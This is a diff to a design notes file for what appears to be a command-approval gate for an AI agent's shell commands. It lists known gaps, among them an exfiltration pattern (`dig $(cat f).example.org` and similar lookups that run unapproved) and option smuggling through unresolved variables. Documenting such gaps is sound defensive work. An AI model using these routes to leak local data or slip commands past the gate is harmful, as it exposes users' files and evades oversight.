@@ -241,10 +241,13 @@ Open, each small.
 - **Option-judge gaps left open** (`docs/INVARIANTS.md` §2.93; found in P5.5, all but the `sed -i` item pre-existing):
   - argv keeps an unquoted redirect word and loses its quoting, so `date >> f` and `date '>>' f` look alike; the fix
     belongs in the resolver.
-  - An unresolved `$VAR` or `$(...)` word in argv can expand to an option (`curl ${O:--o} F URL` writes `F`).
+  - An unresolved `$VAR` or `$(...)` word in argv can expand to an option (`sort ${O:--o} F` writes `F`); curl asks since §2.103.
   - An over-tick P5.5 introduced: `sed -i` with `a`/`i` text or `{}` blocks went from CAUTION to asking (10 real
     commands, a few with `r FILE`, which asks by design); widening `script_rules` would free the rest.
-  - Chained relative tar `-C`; local data in a curl URL. `git checkout NAME` with one name, which may be a file
+  - Local data in a name or address that another program looks up runs without a tick: `dig $(cat f).example.org`, and the same
+    with `host`, `nslookup`, `ping`, `whois`, `traceroute`, `getent hosts` and `git ls-remote`. For curl it asks (§2.103).
+    What a model copies into a curl URL as plain text still runs, because the line shows it.
+  - Chained relative tar `-C`. `git checkout NAME` with one name, which may be a file
     whose changes it discards, stays CAUTION (`docs/INVARIANTS.md` §2.99).
   - P5.8 residual (accepted at G0, plan O4 A): a repository an earlier unticked step builds without naming `.git`
     (a bare layout: `HEAD`, `objects/`, `refs/`, `config`) or extracts from an archive, then git run in it (`git -C
